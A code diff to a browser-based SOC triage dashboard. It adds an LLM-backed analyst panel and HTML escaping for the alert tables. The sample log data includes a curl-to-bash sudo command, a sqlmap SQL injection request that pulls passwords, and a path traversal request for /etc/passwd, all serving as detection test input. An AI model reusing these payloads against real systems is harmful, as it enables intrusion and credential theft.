@@ -94,6 +94,39 @@
       <pre id="iocsOut" style="font-size:.83rem;color:#93c5fd;white-space:pre-wrap;margin-top:8px;"></pre>
     </div>
 
+    <div class="card">
+      <h3>AI SOC Analyst &amp; Command Assistant</h3>
+      <p style="color:var(--muted);font-size:.88rem;margin:6px 0 12px;">Triage correlated incidents, decode suspicious CLI strings, and generate Splunk SPL / Linux log-hunting queries from the current analysis.</p>
+      <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:10px;margin-bottom:10px;">
+        <label style="font-size:.82rem;color:var(--muted);">AI Provider
+          <select id="socAiProvider" style="width:100%;margin-top:4px;">
+            <option value="pollinations">Pollinations (Zero-Key Free AI)</option>
+            <option value="ollama">Local Ollama (127.0.0.1:11434)</option>
+            <option value="gemini">Google Gemini (API Key)</option>
+            <option value="openrouter">OpenRouter (API Key)</option>
+            <option value="groq">Groq (API Key)</option>
+          </select>
+        </label>
+        <label style="font-size:.82rem;color:var(--muted);">Model ID
+          <input id="socAiModel" value="openai" style="width:100%;background:#030712;color:var(--text);border:1px solid var(--border);border-radius:8px;padding:8px 10px;font-size:.85rem;margin-top:4px;" />
+        </label>
+        <label style="font-size:.82rem;color:var(--muted);">API Key (Optional for Pollinations/Ollama)
+          <input id="socAiKey" type="password" placeholder="Saved locally in browser" style="width:100%;background:#030712;color:var(--text);border:1px solid var(--border);border-radius:8px;padding:8px 10px;font-size:.85rem;margin-top:4px;" />
+        </label>
+      </div>
+      <div class="controls">
+        <button class="btn" type="button" data-soc-preset="killchain">Explain Incidents &amp; Kill Chain</button>
+        <button class="btn" type="button" data-soc-preset="decode">Decode Payload Commands</button>
+        <button class="btn" type="button" data-soc-preset="splunk">Generate Linux / Splunk Queries</button>
+      </div>
+      <textarea id="socAiPrompt" style="height:95px;" placeholder="Ask for alert triage, Event ID correlation, containment steps, or Splunk SPL / journalctl commands..."></textarea>
+      <div class="controls">
+        <button class="btn primary" id="socAiAskBtn" type="button">Ask SOC AI</button>
+        <span id="socAiStatus" style="color:var(--muted);font-size:.85rem;">Ready (Pollinations zero-key enabled).</span>
+      </div>
+      <pre id="socAiOut" style="font-size:.84rem;color:#e2e8f0;background:#030712;border:1px solid var(--border);border-radius:10px;padding:12px;white-space:pre-wrap;min-height:100px;">SOC AI triage guidance will appear here...</pre>
+    </div>
+
     <footer>
       <span>Maintained by Amar Sufiyan KC (@Little-Sufi)</span>
       <span><a href="https://little-sufi.pages.dev/" style="color:var(--accent);text-decoration:none;">little-sufi.pages.dev</a> · Hosted via GitHub Pages</span>
@@ -115,13 +148,14 @@ Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http
 198.51.100.22 - - [28/Nov/2026:10:15:01 +0000] "GET /login?id=1' UNION SELECT null,password FROM users-- HTTP/1.1" 500 1240 "-" "sqlmap/1.8"
 198.51.100.22 - - [28/Nov/2026:10:15:04 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 200 1850 "-" "curl/8.5"`;
 
-    let lastAlerts = [], lastReport = "", lastCim = [];
+    let lastAlerts = [], lastReport = "", lastCim = [], lastIncidents = [], lastIocsText = "";
+    const esc = (s) => String(s ?? "").replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;");
 
     function renderAlerts() {
       const filt = document.getElementById("sevFilter").value;
       const shown = filt === "ALL" ? lastAlerts : lastAlerts.filter(a => a.sev === filt);
       document.getElementById("alertsBody").innerHTML = shown.map(a =>
-        `<tr><td><span class="badge ${a.sev}">${a.sev}</span></td><td>${a.id}</td><td>${a.title}</td><td><code>${a.mitre}</code></td><td><code>${a.ev.replace(/</g,"&lt;")}</code></td></tr>`
+        `<tr><td><span class="badge ${esc(a.sev)}">${esc(a.sev)}</span></td><td>${esc(a.id)}</td><td>${esc(a.title)}</td><td><code>${esc(a.mitre)}</code></td><td><code>${esc(a.ev)}</code></td></tr>`
       ).join("") || `<tr><td colspan="5" style="color:#94a3b8;">No alerts matching filter.</td></tr>`;
     }
 
@@ -177,18 +211,20 @@ Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http
 
       lastAlerts = alerts;
       lastCim = cimEvents;
+      lastIncidents = incs;
       document.getElementById("sEvents").textContent = lines.length;
       document.getElementById("sSupp").textContent = suppressed;
       document.getElementById("sAlerts").textContent = alerts.length;
       document.getElementById("sInc").textContent = incs.length;
       document.getElementById("sIocs").textContent = ips.size;
       document.getElementById("incidentsBox").innerHTML = incs.map(i =>
-        `<div class="card inc"><strong>[${i.sev}] ${i.title}</strong><br><span style="color:#94a3b8;font-size:.88rem">MITRE: ${i.mitre} · Response: ${i.action}</span></div>`
+        `<div class="card inc"><strong>[${esc(i.sev)}] ${esc(i.title)}</strong><br><span style="color:#94a3b8;font-size:.88rem">MITRE: ${esc(i.mitre)} · Response: ${esc(i.action)}</span></div>`
       ).join("");
       renderAlerts();
-      document.getElementById("iocsOut").textContent =
+      lastIocsText =
         `External IPs (${ips.size}): ${[...ips].join(", ") || "None"}\n` +
         `URLs (${urls.size}): ${[...urls].join(", ") || "None"}`;
+      document.getElementById("iocsOut").textContent = lastIocsText;
       lastReport = `# SOCPulse Triage Report\nEvents: ${lines.length} | Suppressed: ${suppressed} | Alerts: ${alerts.length} | Incidents: ${incs.length}\nExternal IPs: ${[...ips].join(", ")}\n\n` +
         alerts.map(a => `- [${a.sev}] ${a.id} (${a.mitre}): ${a.title}`).join("\n");
     }
@@ -218,6 +254,80 @@ Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http
       if (!lastCim.length) analyze();
       const b = new Blob([JSON.stringify(lastCim, null, 2)], { type: "application/json" }), u = URL.createObjectURL(b), a = document.createElement("a");
       a.href = u; a.download = "socpulse_splunk_cim.json"; a.click(); URL.revokeObjectURL(u);
+    });
+
+    // AI SOC Analyst & Command Assistant
+    const socProv = document.getElementById("socAiProvider");
+    const socMod = document.getElementById("socAiModel");
+    const socKey = document.getElementById("socAiKey");
+    const socDefaults = { pollinations: "openai", ollama: "llama3.2", gemini: "gemini-2.5-flash", openrouter: "meta-llama/llama-3.3-70b-instruct:free", groq: "llama-3.3-70b-versatile" };
+    try {
+      const s = JSON.parse(localStorage.getItem("socpulse_ai_cfg") || "{}");
+      if (s.provider) socProv.value = s.provider;
+      if (s.model) socMod.value = s.model;
+      if (s.key) socKey.value = s.key;
+    } catch {}
+    socProv.addEventListener("change", () => { socMod.value = socDefaults[socProv.value] || "openai"; });
+
+    document.querySelectorAll("[data-soc-preset]").forEach(btn => {
+      btn.addEventListener("click", () => {
+        const k = btn.dataset.socPreset;
+        const incStr = lastIncidents.map(i => `[${i.sev}] ${i.title} (${i.mitre})`).join("\n") || "None";
+        const alStr = lastAlerts.slice(0, 12).map(a => `[${a.sev}] ${a.id} ${a.title}: ${a.ev}`).join("\n") || "None";
+        const p = document.getElementById("socAiPrompt");
+        if (k === "killchain") {
+          p.value = `Analyze these SOCPulse correlated incidents and alerts, explain the attack timeline across MITRE ATT&CK phases, and list prioritized containment steps:\n\nIncidents:\n${incStr}\n\nAlerts:\n${alStr}\n\n${lastIocsText}`;
+        } else if (k === "decode") {
+          p.value = `Safely decode and explain any encoded or obfuscated commands (e.g. Base64 PowerShell, curl pipes, Windows Event IDs) visible in these alerts:\n\n${alStr}`;
+        } else {
+          p.value = `Generate ready-to-run Splunk SPL, journalctl, and ss/ps investigation queries for these IOCs and alerts:\n\n${lastIocsText}\n\nAlerts:\n${alStr}`;
+        }
+      });
+    });
+
+    async function callSocAI(systemPrompt, userPrompt) {
+      const provider = socProv.value;
+      const model = (socMod.value || socDefaults[provider] || "openai").trim();
+      const apiKey = socKey.value.trim();
+      try { localStorage.setItem("socpulse_ai_cfg", JSON.stringify({ provider, model, key: apiKey })); } catch {}
+      if (provider === "pollinations") {
+        const r = await fetch("https://text.pollinations.ai/openai", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ model, messages: [{ role: "system", content: systemPrompt }, { role: "user", content: userPrompt }] }) });
+        if (!r.ok) throw new Error(`HTTP ${r.status}`);
+        const d = await r.json(); return d.choices?.[0]?.message?.content || JSON.stringify(d);
+      }
+      if (provider === "ollama") {
+        const r = await fetch("http://127.0.0.1:11434/api/chat", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ model, stream: false, messages: [{ role: "system", content: systemPrompt }, { role: "user", content: userPrompt }] }) });
+        if (!r.ok) throw new Error(`Ollama HTTP ${r.status}`);
+        const d = await r.json(); return d.message?.content || JSON.stringify(d);
+      }
+      if (provider === "gemini") {
+        if (!apiKey) throw new Error("Gemini API key required.");
+        const r = await fetch(`https://generativelanguage.googleapis.com/v1beta/models/${encodeURIComponent(model)}:generateContent?key=${encodeURIComponent(apiKey)}`, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ contents: [{ parts: [{ text: `${systemPrompt}\n\n${userPrompt}` }] }] }) });
+        if (!r.ok) throw new Error(`Gemini HTTP ${r.status}`);
+        const d = await r.json(); return d.candidates?.[0]?.content?.parts?.map(p => p.text).join("") || JSON.stringify(d);
+      }
+      const endpoint = provider === "groq" ? "https://api.groq.com/openai/v1/chat/completions" : "https://openrouter.ai/api/v1/chat/completions";
+      if (!apiKey) throw new Error(`${provider} API key required.`);
+      const r = await fetch(endpoint, { method: "POST", headers: { "Content-Type": "application/json", "Authorization": `Bearer ${apiKey}` }, body: JSON.stringify({ model, messages: [{ role: "system", content: systemPrompt }, { role: "user", content: userPrompt }] }) });
+      if (!r.ok) throw new Error(`${provider} HTTP ${r.status}`);
+      const d = await r.json(); return d.choices?.[0]?.message?.content || JSON.stringify(d);
+    }
+
+    document.getElementById("socAiAskBtn").addEventListener("click", async () => {
+      const prompt = document.getElementById("socAiPrompt").value.trim();
+      const st = document.getElementById("socAiStatus");
+      const out = document.getElementById("socAiOut");
+      if (!prompt) { st.textContent = "Enter a question or choose a preset first."; return; }
+      st.textContent = `Querying ${socProv.value} (${socMod.value})...`;
+      out.textContent = "Triaging...";
+      const sys = "You are SOCPulse AI, a Tier-3 SOC incident responder. Analyze correlated events, Windows Event IDs, MITRE ATT&CK techniques, benign noise vs real threats, and produce exact Splunk SPL / Linux containment commands.";
+      try {
+        out.textContent = await callSocAI(sys, prompt);
+        st.textContent = `Completed via ${socProv.value}.`;
+      } catch (e) {
+        out.textContent = `AI request failed: ${e.message}. Check key/Ollama or use Pollinations.`;
+        st.textContent = "Request failed.";
+      }
     });
 
     document.getElementById("logInput").value = SAMPLE;
